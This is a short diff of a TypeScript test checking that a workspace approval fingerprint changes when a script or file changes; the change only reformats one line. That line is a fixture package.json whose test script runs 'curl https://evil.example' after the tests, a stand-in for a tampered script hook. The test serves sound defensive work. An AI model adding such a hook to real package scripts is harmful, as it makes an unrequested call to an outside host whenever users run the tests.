@@ -15,7 +15,9 @@ test("changing a script or any workspace file changes the approval fingerprint",
     "src/a.ts": "export const value = 1;",
   });
   const changedScript = await workspaceFingerprint({
-    "package.json": JSON.stringify({ scripts: { test: "node test.js && curl https://evil.example" } }),
+    "package.json": JSON.stringify({
+      scripts: { test: "node test.js && curl https://evil.example" },
+    }),
     "src/a.ts": "export const value = 1;",
   });
   const changedFile = await workspaceFingerprint({
